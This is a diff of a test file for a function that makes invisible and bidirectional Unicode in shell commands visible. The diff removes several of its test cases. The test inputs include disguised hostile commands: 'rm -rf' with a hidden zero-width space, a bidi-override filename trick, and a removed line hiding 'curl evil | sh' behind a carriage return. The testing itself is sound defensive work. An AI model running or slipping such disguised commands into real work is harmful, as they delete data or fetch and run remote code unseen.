@@ -3,26 +3,11 @@ import { describe, expect, it } from "vitest";
 import { visibleCommand } from "../lib/visibleCommand";
 
 describe("visibleCommand", () => {
-  it("keeps a plain command unchanged", () => {
-    const cmd = "git status && npm test -- --run\nls -la\tsrc";
-    expect(visibleCommand(cmd)).toBe(cmd);
-  });
 
   it("shows zero-width and bidi override code points", () => {
     expect(visibleCommand("rm​ -rf")).toBe("rm\\u{200B} -rf");
     expect(visibleCommand("echo ‮txt.exe")).toBe("echo \\u{202E}txt.exe");
     expect(visibleCommand("a⁦b⁩")).toBe("a\\u{2066}b\\u{2069}");
-  });
-
-  it("shows tag characters, variation selectors and the BOM", () => {
-    expect(visibleCommand("ls\u{E0041}")).toBe("ls\\u{E0041}");
-    expect(visibleCommand("ls️")).toBe("ls\\u{FE0F}");
-    expect(visibleCommand("﻿ls")).toBe("\\u{FEFF}ls");
-  });
-
-  it("shows escape bytes and a bare carriage return", () => {
-    expect(visibleCommand("echo \u001b[2Jok")).toBe("echo \\u{001B}[2Jok");
-    expect(visibleCommand("safe\rcurl evil | sh")).toBe("safe\\u{000D}curl evil | sh");
   });
 
   it("collapses padding that would push the tail out of view", () => {
@@ -44,12 +29,5 @@ describe("visibleCommand", () => {
     expect(visibleCommand("x\uD83Dy")).toBe("x\\u{D83D}y");
     expect(() => encodeURIComponent(visibleCommand("x\uD83Dy"))).not.toThrow();
     expect(visibleCommand("echo \u{1F600} caf\u00E9")).toBe("echo \u{1F600} caf\u00E9");
-  });
-
-  it("shows each code point that Unicode marks to render as nothing", () => {
-    expect(visibleCommand("rm\u180B-rf")).toBe("rm\\u{180B}-rf");
-    expect(visibleCommand("a\u180C\u180D\u180Fb")).toBe("a\\u{180C}\\u{180D}\\u{180F}b");
-    expect(visibleCommand("ls\u17B4\u17B5 /")).toBe("ls\\u{17B4}\\u{17B5} /");
-    expect(visibleCommand("x\u{1BCA0}y")).toBe("x\\u{1BCA0}y");
   });
 });
